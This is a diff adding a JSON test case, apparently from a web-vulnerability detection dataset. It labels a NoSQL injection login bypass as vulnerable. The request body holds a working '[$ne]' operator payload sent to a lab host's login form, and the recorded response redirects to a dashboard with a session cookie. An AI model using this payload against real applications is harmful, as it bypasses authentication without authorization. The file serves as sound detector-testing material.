@@ -1,0 +1,33 @@
+{
+  "id": "NOSQLI-V004",
+  "family": "nosql_injection",
+  "label": "vulnerable",
+  "reference": "OWASP WSTG-INPV-05.6: bracket operator login",
+  "description": "PHP/Express form login with [$ne] operators returns a session",
+  "transaction": {
+    "request": {
+      "method": "POST",
+      "url": "http://lab.local/login",
+      "headers": {
+        "Host": "lab.local",
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "username[$ne]=x&password[$ne]=x",
+      "parameters": {
+        "username[$ne]": "x",
+        "password[$ne]": "x"
+      }
+    },
+    "response": {
+      "status_code": 302,
+      "headers": {
+        "Location": "/dashboard",
+        "Set-Cookie": "sid=dummy2"
+      },
+      "body": null
+    }
+  },
+  "expected": [
+    "NoSQL Injection (possible authentication bypass)"
+  ]
+}
